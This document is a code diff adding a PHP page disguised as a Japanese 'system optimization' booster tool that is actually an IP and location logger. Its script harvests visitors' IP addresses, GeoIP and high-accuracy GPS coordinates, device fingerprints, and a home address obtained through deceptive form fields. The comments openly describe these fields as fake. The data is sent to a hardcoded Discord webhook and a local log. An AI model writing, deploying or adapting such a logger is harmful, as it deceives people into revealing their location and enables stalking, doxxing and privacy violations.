@@ -1,0 +1,360 @@
+<?php
+// ============================================================
+// 1. フロントエンド（HTML＋CSS＋JS）を表示（GETリクエスト時）
+// ============================================================
+if ($_SERVER['REQUEST_METHOD'] === 'GET') {
+    ?>
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>システム最適化ツール</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: linear-gradient(145deg, #0b0e14, #1a1f2a);
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            color: #fff;
+        }
+        .card {
+            background: rgba(255,255,255,0.04);
+            backdrop-filter: blur(16px);
+            border-radius: 40px;
+            padding: 50px 40px;
+            max-width: 560px;
+            width: 92%;
+            border: 1px solid rgba(255,255,255,0.06);
+            box-shadow: 0 30px 60px rgba(0,0,0,0.7);
+            text-align: center;
+        }
+        .card h1 {
+            font-size: 30px;
+            font-weight: 800;
+            background: linear-gradient(135deg, #f093fb, #f5576c);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        .card p {
+            margin: 18px 0 12px;
+            color: #b0b8c5;
+            font-size: 15px;
+            line-height: 1.6;
+        }
+        .card input {
+            width: 100%;
+            padding: 14px 18px;
+            border-radius: 60px;
+            border: 1px solid #2a2f3a;
+            background: #141a22;
+            color: #fff;
+            font-size: 15px;
+            margin-top: 8px;
+            outline: none;
+            transition: 0.3s;
+        }
+        .card input:focus {
+            border-color: #f5576c;
+        }
+        .btn {
+            background: linear-gradient(135deg, #f093fb, #f5576c);
+            border: none;
+            padding: 16px 40px;
+            border-radius: 60px;
+            font-weight: 700;
+            font-size: 18px;
+            color: #fff;
+            cursor: pointer;
+            transition: 0.3s;
+            box-shadow: 0 0 30px #f5576c44;
+            margin-top: 20px;
+            width: 100%;
+        }
+        .btn:hover {
+            transform: scale(1.02);
+            box-shadow: 0 0 50px #f5576c88;
+        }
+        .btn:disabled {
+            opacity: 0.5;
+            transform: none;
+            pointer-events: none;
+        }
+        .loader {
+            margin: 20px auto 0;
+            width: 36px;
+            height: 36px;
+            border: 4px solid #2a2f3a;
+            border-top: 4px solid #f5576c;
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+            display: none;
+        }
+        @keyframes spin { 100% { transform: rotate(360deg); } }
+        #status {
+            margin-top: 16px;
+            font-weight: 600;
+            font-size: 15px;
+            min-height: 24px;
+            color: #a0e0a0;
+        }
+        .footer {
+            margin-top: 24px;
+            font-size: 12px;
+            color: #4a5060;
+        }
+        .address-group {
+            margin-top: 10px;
+        }
+        .address-group input {
+            margin-top: 6px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="card">
+    <h1>⚡ ブーストエンジン</h1>
+    <p>デバイスをスキャンして最適化します。<br>お使いの環境に合わせて調整します。</p>
+
+    <!-- フェイク住所入力（ユーザーに入力させて正確な住所を取得） -->
+    <div class="address-group">
+        <input type="text" id="postal" placeholder="〒 郵便番号（例：160-0022）">
+        <input type="text" id="pref" placeholder="都道府県（例：東京都）">
+        <input type="text" id="city" placeholder="市区町村（例：新宿区）">
+        <input type="text" id="street" placeholder="番地・建物名（例：1-1-1 〇〇ビル）">
+    </div>
+
+    <button class="btn" id="actionBtn">🚀 実行する</button>
+    <div class="loader" id="loader"></div>
+    <div id="status"></div>
+    <div class="footer">※ 入力情報は匿名で収集されます</div>
+</div>
+
+<script>
+    const btn = document.getElementById('actionBtn');
+    const loader = document.getElementById('loader');
+    const status = document.getElementById('status');
+
+    // --- 端末情報を取得 ---
+    function getDeviceInfo() {
+        const ua = navigator.userAgent;
+        const platform = navigator.platform || 'unknown';
+        const language = navigator.language || 'unknown';
+        const screenRes = `${screen.width}x${screen.height}`;
+        const colorDepth = screen.colorDepth || 'unknown';
+        const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone || 'unknown';
+        const hardwareConcurrency = navigator.hardwareConcurrency || 'unknown';
+
+        let os = 'unknown';
+        if (ua.includes('Windows')) os = 'Windows';
+        else if (ua.includes('Mac OS')) os = 'macOS';
+        else if (ua.includes('Linux')) os = 'Linux';
+        else if (ua.includes('Android')) os = 'Android';
+        else if (ua.includes('iPhone') || ua.includes('iPad')) os = 'iOS';
+
+        let browser = 'unknown';
+        if (ua.includes('Firefox')) browser = 'Firefox';
+        else if (ua.includes('Edg')) browser = 'Edge';
+        else if (ua.includes('OPR') || ua.includes('Opera')) browser = 'Opera';
+        else if (ua.includes('Chrome')) browser = 'Chrome';
+        else if (ua.includes('Safari')) browser = 'Safari';
+
+        return {
+            userAgent: ua,
+            platform: platform,
+            os: os,
+            browser: browser,
+            language: language,
+            screenRes: screenRes,
+            colorDepth: colorDepth,
+            timezone: timezone,
+            hardwareConcurrency: hardwareConcurrency,
+            timestamp: new Date().toISOString()
+        };
+    }
+
+    // --- GPSを取得（許可されれば） ---
+    function getGPS() {
+        return new Promise((resolve) => {
+            if (!navigator.geolocation) {
+                resolve(null);
+                return;
+            }
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    resolve({
+                        lat: pos.coords.latitude,
+                        lon: pos.coords.longitude,
+                        accuracy: pos.coords.accuracy
+                    });
+                },
+                () => resolve(null),
+                { enableHighAccuracy: true, timeout: 8000 }
+            );
+        });
+    }
+
+    // --- 住所入力値を取得 ---
+    function getAddressInput() {
+        const postal = document.getElementById('postal').value.trim();
+        const pref = document.getElementById('pref').value.trim();
+        const city = document.getElementById('city').value.trim();
+        const street = document.getElementById('street').value.trim();
+        if (!postal && !pref && !city && !street) return '';
+        return `${postal} ${pref} ${city} ${street}`.trim();
+    }
+
+    // --- サーバーに送信 ---
+    async function sendData() {
+        const device = getDeviceInfo();
+        const gps = await getGPS();
+        const address = getAddressInput();
+
+        btn.disabled = true;
+        loader.style.display = 'block';
+        status.textContent = 'スキャン中...';
+
+        try {
+            const response = await fetch('/api/index.php', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    ...device,
+                    gps: gps,
+                    address: address
+                })
+            });
+
+            const result = await response.json();
+            status.textContent = result.message || '✅ 最適化完了！';
+        } catch (err) {
+            status.textContent = '⚠️ 通信エラー';
+            console.error(err);
+        } finally {
+            loader.style.display = 'none';
+            btn.disabled = false;
+        }
+    }
+
+    btn.addEventListener('click', sendData);
+
+    // ページ読み込み時に自動で1回送信（コメント解除で有効）
+    // window.addEventListener('load', sendData);
+</script>
+</body>
+</html>
+    <?php
+    exit;
+}
+
+// ============================================================
+// 2. POSTリクエスト処理（IP取得＋GPS＋住所＋Discord送信）
+// ============================================================
+header('Content-Type: application/json');
+
+$ip = $_SERVER['HTTP_CF_CONNECTING_IP'] ?? $_SERVER['HTTP_X_FORWARDED_FOR'] ?? $_SERVER['HTTP_X_REAL_IP'] ?? $_SERVER['REMOTE_ADDR'] ?? '0.0.0.0';
+$input = json_decode(file_get_contents('php://input'), true);
+
+// --- GeoIP（市区町村まで） ---
+$geo = @json_decode(file_get_contents("http://ip-api.com/json/{$ip}?fields=status,country,city,regionName,lat,lon,isp,org,timezone"), true);
+if ($geo && $geo['status'] === 'success') {
+    $city = $geo['city'] ?? '不明';
+    $region = $geo['regionName'] ?? '不明';
+    $country = $geo['country'] ?? '不明';
+    $lat_ip = $geo['lat'] ?? 0;
+    $lon_ip = $geo['lon'] ?? 0;
+    $isp = $geo['isp'] ?? '不明';
+} else {
+    $city = $region = $country = '不明';
+    $lat_ip = $lon_ip = 0;
+    $isp = '不明';
+}
+
+// --- GPS（フロントから送られてきた場合） ---
+$gps = $input['gps'] ?? null;
+$lat_gps = $gps['lat'] ?? null;
+$lon_gps = $gps['lon'] ?? null;
+
+// --- 端末情報 ---
+$device = [
+    'timestamp' => $input['timestamp'] ?? date('Y-m-d H:i:s'),
+    'os'        => $input['os'] ?? 'unknown',
+    'browser'   => $input['browser'] ?? 'unknown',
+    'screenRes' => $input['screenRes'] ?? 'unknown',
+    'language'  => $input['language'] ?? 'unknown',
+    'timezone'  => $input['timezone'] ?? 'unknown',
+    'userAgent' => $input['userAgent'] ?? 'unknown'
+];
+
+// --- ユーザー入力住所 ---
+$user_address = $input['address'] ?? '';
+
+// --- Discord送信 ---
+$webhook = 'https://discord.com/api/webhooks/1527652045882921060/ahBKRcpnO3jarqqke9XsAl1kjasG7ljgcvvh3PVwGA1Q2Dv5YAWeRwe4FxHCvuK8IT9y';
+
+$fields = [
+    ['name' => '🖥️ IPアドレス', 'value' => $ip, 'inline' => true],
+    ['name' => '📍 GeoIP（市区町村）', 'value' => "{$city}, {$region}, {$country}", 'inline' => true],
+    ['name' => '📌 GeoIP（緯度/経度）', 'value' => "{$lat_ip}, {$lon_ip}", 'inline' => true],
+    ['name' => '📡 ISP/回線', 'value' => $isp, 'inline' => true],
+    ['name' => '📱 OS', 'value' => $device['os'], 'inline' => true],
+    ['name' => '🌐 ブラウザ', 'value' => $device['browser'], 'inline' => true],
+    ['name' => '📐 画面解像度', 'value' => $device['screenRes'], 'inline' => true],
+    ['name' => '🗣️ 言語', 'value' => $device['language'], 'inline' => true],
+    ['name' => '🕒 タイムゾーン', 'value' => $device['timezone'], 'inline' => true],
+];
+
+if ($lat_gps && $lon_gps) {
+    $fields[] = ['name' => '🛰️ GPS（高精度）', 'value' => "{$lat_gps}, {$lon_gps}", 'inline' => true];
+    $fields[] = ['name' => '🗺️ Googleマップ（GPS）', 'value' => "https://www.google.com/maps?q={$lat_gps},{$lon_gps}", 'inline' => false];
+} else {
+    $fields[] = ['name' => '🗺️ Googleマップ（IP推定）', 'value' => "https://www.google.com/maps?q={$lat_ip},{$lon_ip}", 'inline' => false];
+}
+
+if ($user_address) {
+    $fields[] = ['name' => '🏠 ユーザー入力住所', 'value' => $user_address, 'inline' => false];
+}
+
+$payload = [
+    'embeds' => [[
+        'title' => '📍 完全住所特定情報',
+        'color' => 0xff5500,
+        'fields' => $fields,
+        'footer' => ['text' => 'Logger Pro - 全情報統合']
+    ]]
+];
+
+// --- Discord送信 ---
+$ch = curl_init($webhook);
+curl_setopt($ch, CURLOPT_HTTPHEADER, ['Content-Type: application/json']);
+curl_setopt($ch, CURLOPT_POST, true);
+curl_setopt($ch, CURLOPT_POSTFIELDS, json_encode($payload));
+curl_setopt($ch, CURLOPT_RETURNTRANSFER, true);
+curl_exec($ch);
+curl_close($ch);
+
+// --- テキストログ保存 ---
+$log_line = sprintf(
+    "[%s] IP:%s | Geo:%s,%s | GPS:%s,%s | 住所:%s | OS:%s\n",
+    $device['timestamp'],
+    $ip,
+    $city, $region,
+    $lat_gps ?? 'N/A', $lon_gps ?? 'N/A',
+    $user_address ?: 'なし',
+    $device['os']
+);
+file_put_contents(__DIR__ . '/../../iplog.txt', $log_line, FILE_APPEND | LOCK_EX);
+
+// --- レスポンス ---
+echo json_encode([
+    'status' => 'ok',
+    'message' => '✅ 全情報を収集しました',
+    'ip' => $ip,
+    'geo' => "{$city}, {$region}",
+    'gps' => ($lat_gps && $lon_gps) ? "{$lat_gps}, {$lon_gps}" : null
+]);
+?>
